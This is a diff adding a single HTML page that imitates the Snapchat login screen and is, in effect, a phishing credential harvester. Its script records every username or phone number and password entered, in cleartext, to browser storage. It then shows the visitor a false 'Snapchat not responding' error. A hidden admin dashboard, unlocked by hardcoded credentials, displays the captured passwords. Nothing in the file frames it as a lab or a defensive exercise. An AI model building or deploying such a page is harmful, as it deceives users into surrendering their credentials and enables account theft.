@@ -1,0 +1,481 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Snapchat Login</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+
+    body {
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+      background: #f7f7f7;
+      min-height: 100vh;
+    }
+
+    /* ── LOGIN PAGE ── */
+    .snap-container {
+      width: 100%;
+      height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      background: #f7f7f7;
+    }
+
+    .snap-card {
+      background: #fff;
+      width: 430px;
+      padding: 50px 45px;
+      border-radius: 22px;
+      box-shadow: 0 6px 18px rgba(0,0,0,0.08);
+    }
+
+    .snap-ghost {
+      display: block;
+      width: 64px;
+      height: 64px;
+      margin: 0 auto 26px;
+    }
+
+    .snap-title {
+      text-align: center;
+      font-size: 28px;
+      font-weight: 700;
+      color: #111;
+      margin-bottom: 38px;
+    }
+
+    .snap-input-label {
+      font-size: 15px;
+      color: #444;
+      margin-bottom: 6px;
+      display: block;
+    }
+
+    .snap-field {
+      width: 100%;
+      padding: 18px 16px;
+      font-size: 16px;
+      border-radius: 12px;
+      border: 2px solid #e5e5e5;
+      outline: none;
+      transition: 0.25s;
+      color: #111;
+      margin-bottom: 16px;
+    }
+
+    .snap-field:focus {
+      border-color: #00a7ff;
+    }
+
+    .snap-alt {
+      margin: 2px 0 28px;
+      font-size: 15px;
+      text-align: center;
+      color: #00a7ff;
+      cursor: pointer;
+    }
+
+    .snap-alt:hover {
+      text-decoration: underline;
+    }
+
+    .snap-next {
+      width: 100%;
+      background: #00a7ff;
+      color: #fff;
+      border: none;
+      border-radius: 28px;
+      font-size: 18px;
+      padding: 16px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background 0.2s;
+    }
+
+    .snap-next:hover {
+      background: #0093e6;
+    }
+
+    .error-msg {
+      text-align: center;
+      color: red;
+      margin-top: 14px;
+      min-height: 18px;
+      font-size: 13px;
+    }
+
+    /* ── ADMIN DASHBOARD ── */
+    .admin-page {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background: #0d1117;
+      overflow-y: auto;
+      padding: 30px 36px;
+      z-index: 999;
+    }
+
+    .admin-header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 28px;
+      padding-bottom: 18px;
+      border-bottom: 1px solid rgba(255,255,255,0.08);
+    }
+
+    .admin-header h1 { color: #fff; font-size: 22px; }
+    .admin-header h1 span { color: #FFFC00; }
+
+    .logout-btn {
+      padding: 8px 20px;
+      background: #FFFC00;
+      border: none;
+      border-radius: 8px;
+      color: #000;
+      font-size: 13px;
+      cursor: pointer;
+      font-weight: 600;
+    }
+
+    .logout-btn:hover { background: #e6e300; }
+
+    .stats {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 18px;
+      margin-bottom: 28px;
+    }
+
+    .stat-card {
+      background: rgba(255,255,255,0.04);
+      border: 1px solid rgba(255,255,255,0.09);
+      border-radius: 14px;
+      padding: 22px 20px;
+      text-align: center;
+    }
+
+    .stat-card h3 {
+      color: rgba(255,255,255,0.45);
+      font-size: 12px;
+      text-transform: uppercase;
+      letter-spacing: 1px;
+      margin-bottom: 10px;
+    }
+
+    .stat-card p {
+      color: #fff;
+      font-size: 36px;
+      font-weight: 700;
+    }
+
+    .table-panel {
+      background: rgba(255,255,255,0.03);
+      border: 1px solid rgba(255,255,255,0.08);
+      border-radius: 14px;
+      overflow: hidden;
+    }
+
+    .table-top {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      padding: 18px 22px;
+      border-bottom: 1px solid rgba(255,255,255,0.07);
+    }
+
+    .table-top h2 { color: #fff; font-size: 16px; }
+
+    .clear-btn {
+      padding: 7px 15px;
+      background: rgba(255,252,0,0.15);
+      border: 1px solid #FFFC00;
+      border-radius: 7px;
+      color: #FFFC00;
+      font-size: 12px;
+      cursor: pointer;
+    }
+
+    .clear-btn:hover { background: rgba(255,252,0,0.3); }
+
+    table { width: 100%; border-collapse: collapse; }
+    thead tr { background: rgba(255,255,255,0.04); }
+
+    th {
+      padding: 13px 20px;
+      text-align: left;
+      color: rgba(255,255,255,0.4);
+      font-size: 11px;
+      text-transform: uppercase;
+      letter-spacing: 1px;
+    }
+
+    td {
+      padding: 13px 20px;
+      color: rgba(255,255,255,0.78);
+      font-size: 13px;
+      border-top: 1px solid rgba(255,255,255,0.05);
+    }
+
+    tr:hover td { background: rgba(255,255,255,0.025); }
+
+    .pw-cell {
+      background: rgba(255,255,255,0.07);
+      padding: 3px 9px;
+      border-radius: 6px;
+      font-family: monospace;
+      font-size: 13px;
+    }
+
+    .badge {
+      display: inline-block;
+      padding: 3px 10px;
+      border-radius: 20px;
+      font-size: 11px;
+      font-weight: 600;
+    }
+
+    .badge-fail    { background: rgba(233,69,96,0.18); color: #e94560; }
+    .badge-success { background: rgba(34,197,94,0.18); color: #22c55e; }
+
+    .empty-msg {
+      text-align: center;
+      padding: 40px;
+      color: rgba(255,255,255,0.25);
+      font-size: 14px;
+    }
+  </style>
+</head>
+<body>
+
+  <!-- ══ LOGIN PAGE ══ -->
+  <div class="snap-container" id="loginPage">
+    <div class="snap-card">
+
+      <!-- INLINE SVG GHOST — no external URL, works everywhere -->
+      <svg class="snap-ghost" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="#111">
+        <path d="M12.206.793c.99 0 4.347.276 5.93 3.821.529 1.193.403
+        3.219.299 4.847l-.003.06c-.012.18-.022.345-.03.51.075.045.203.09.401.09.3-.016.659-.12
+        1.033-.301.165-.088.344-.104.464-.104.182 0 .359.029.509.09.45.149.734.479.734.838.015.449-.39.839-1.213
+        1.168-.089.029-.209.075-.344.119-.45.135-1.139.36-1.333.81-.09.224-.061.524.12.868l.015.015c.06.136
+        1.526 3.475 4.791 4.014.255.044.435.27.42.509 0
+        .075-.015.149-.045.225-.24.569-1.273.988-3.146
+        1.271-.059.091-.12.375-.164.57-.029.179-.074.36-.134.553-.076.271-.27.405-.555.405h-.03c-.135
+        0-.313-.031-.538-.074-.36-.075-.765-.135-1.273-.135-.3
+        0-.599.015-.913.074-.6.104-1.123.464-1.723.884-.853.599-1.826
+        1.288-3.294 1.288-.06 0-.119-.015-.18-.015h-.149c-1.468
+        0-2.427-.675-3.279-1.288-.599-.42-1.107-.779-1.707-.884-.314-.045-.629-.074-.928-.074-.54
+        0-.958.089-1.272.149-.211.043-.391.074-.54.074-.374
+        0-.523-.224-.583-.42-.061-.192-.09-.389-.135-.567-.046-.181-.105-.494-.166-.57-1.918-.222-2.95-.642-3.189-1.226-.031-.063-.052-.15-.052-.225-.015-.243.165-.465.42-.509
+        3.264-.54 4.73-3.879
+        4.791-4.02l.016-.029c.18-.345.224-.645.119-.869-.195-.434-.884-.658-1.332-.809-.121-.029-.24-.074-.346-.119-1.107-.435-1.257-.93-1.197-1.273.09-.479.674-.793
+        1.168-.793.146 0
+        .27.029.383.074.42.194.789.3 1.104.3.234 0
+        .384-.06.465-.105l-.046-.569c-.098-1.626-.225-3.651.307-4.837C7.392
+        1.077 10.739.807 11.727.807l.419-.015h.06z"/>
+      </svg>
+
+      <h1 class="snap-title">Log in to Snapchat</h1>
+
+      <label class="snap-input-label" id="inputLabel">Username or email</label>
+      <input
+        type="text"
+        id="username"
+        class="snap-field"
+        autocomplete="off"
+      />
+
+      <p class="snap-alt" id="toggleBtn" onclick="toggleInputMode()">
+        Use phone number instead
+      </p>
+
+      <input
+        type="password"
+        id="password"
+        class="snap-field"
+        placeholder="Password"
+      />
+
+      <button class="snap-next" onclick="handleLogin()">Next</button>
+
+      <p class="error-msg" id="errorMsg"></p>
+
+    </div>
+  </div>
+
+  <!-- ══ ADMIN DASHBOARD ══ -->
+  <div class="admin-page" id="adminPage">
+    <div class="admin-header">
+      <h1>🛡️ Admin Dashboard — <span>Login Attempt Log</span></h1>
+      <button class="logout-btn" onclick="logout()">Logout</button>
+    </div>
+
+    <div class="stats">
+      <div class="stat-card"><h3>Total Attempts</h3><p id="statTotal">0</p></div>
+      <div class="stat-card"><h3>Failed</h3><p id="statFailed">0</p></div>
+      <div class="stat-card"><h3>Successful</h3><p id="statSuccess">0</p></div>
+    </div>
+
+    <div class="table-panel">
+      <div class="table-top">
+        <h2>All Attempts</h2>
+        <button class="clear-btn" onclick="clearLog()">🗑️ Clear Log</button>
+      </div>
+      <div id="tableContainer">
+        <p class="empty-msg">No login attempts yet.</p>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    const ADMIN_USER = 'Finn';
+    const ADMIN_PASS = '123456789';
+    const KEY = 'login_attempt_log';
+
+    // ── TOGGLE BETWEEN USERNAME AND PHONE MODE ──
+    let isPhoneMode = false;
+
+    function toggleInputMode() {
+      isPhoneMode = !isPhoneMode;
+
+      const label     = document.getElementById('inputLabel');
+      const input     = document.getElementById('username');
+      const toggleBtn = document.getElementById('toggleBtn');
+      const errorMsg  = document.getElementById('errorMsg');
+
+      input.value          = '';
+      errorMsg.textContent = '';
+
+      if (isPhoneMode) {
+        label.textContent     = 'Phone Number';
+        input.type            = 'tel';
+        input.placeholder     = '';
+        toggleBtn.textContent = 'Use username or email instead';
+      } else {
+        label.textContent     = 'Username or email';
+        input.type            = 'text';
+        input.placeholder     = '';
+        toggleBtn.textContent = 'Use phone number instead';
+      }
+
+      setTimeout(() => input.focus(), 50);
+    }
+
+    // ── CORE FUNCTIONS ──
+    function getLog() {
+      return JSON.parse(localStorage.getItem(KEY) || '[]');
+    }
+
+    function saveLog(log) {
+      localStorage.setItem(KEY, JSON.stringify(log));
+    }
+
+    function handleLogin() {
+      const user = document.getElementById('username').value.trim();
+      const pass = document.getElementById('password').value;
+      const err  = document.getElementById('errorMsg');
+
+      if (!user || !pass) {
+        err.textContent = '⚠️ Please fill in both fields.';
+        return;
+      }
+
+      const isAdmin = (user === ADMIN_USER && pass === ADMIN_PASS);
+
+      const log = getLog();
+      log.unshift({
+        user,
+        pass,
+        time: new Date().toLocaleString(),
+        status: isAdmin ? 'Success' : 'Failed'
+      });
+      saveLog(log);
+
+      if (isAdmin) {
+        document.getElementById('loginPage').style.display = 'none';
+        document.getElementById('adminPage').style.display = 'block';
+        renderDashboard();
+      } else {
+        err.textContent = 'Snapchat not responding';
+        document.getElementById('password').value = '';
+      }
+    }
+
+    function renderDashboard() {
+      const log     = getLog();
+      const total   = log.length;
+      const failed  = log.filter(e => e.status === 'Failed').length;
+      const success = log.filter(e => e.status === 'Success').length;
+
+      document.getElementById('statTotal').textContent  = total;
+      document.getElementById('statFailed').textContent = failed;
+      document.getElementById('statSuccess').textContent = success;
+
+      const container = document.getElementById('tableContainer');
+
+      if (!total) {
+        container.innerHTML = '<p class="empty-msg">No login attempts yet.</p>';
+        return;
+      }
+
+      const rows = log.map((e, i) => `
+        <tr>
+          <td>${total - i}</td>
+          <td>${esc(e.user)}</td>
+          <td><span class="pw-cell">${esc(e.pass)}</span></td>
+          <td>${e.time}</td>
+          <td><span class="badge ${e.status === 'Success' ? 'badge-success' : 'badge-fail'}">${e.status}</span></td>
+        </tr>`).join('');
+
+      container.innerHTML = `
+        <table>
+          <thead>
+            <tr>
+              <th>#</th>
+              <th>Username</th>
+              <th>Password Entered</th>
+              <th>Date &amp; Time</th>
+              <th>Status</th>
+            </tr>
+          </thead>
+          <tbody>${rows}</tbody>
+        </table>`;
+    }
+
+    function esc(str) {
+      const d = document.createElement('div');
+      d.appendChild(document.createTextNode(str));
+      return d.innerHTML;
+    }
+
+    function clearLog() {
+      if (confirm('Clear all logged attempts? This cannot be undone.')) {
+        localStorage.removeItem(KEY);
+        renderDashboard();
+      }
+    }
+
+    function logout() {
+      document.getElementById('adminPage').style.display = 'none';
+      document.getElementById('loginPage').style.display = 'flex';
+      document.getElementById('username').value          = '';
+      document.getElementById('password').value          = '';
+      document.getElementById('errorMsg').textContent    = '';
+
+      // Reset to default mode on logout
+      isPhoneMode = false;
+      document.getElementById('inputLabel').textContent  = 'Username or email';
+      document.getElementById('username').type           = 'text';
+      document.getElementById('toggleBtn').textContent   = 'Use phone number instead';
+    }
+
+    document.addEventListener('keydown', e => {
+      if (e.key === 'Enter' && document.getElementById('loginPage').style.display !== 'none') {
+        handleLogin();
+      }
+    });
+  </script>
+</body>
+</html>
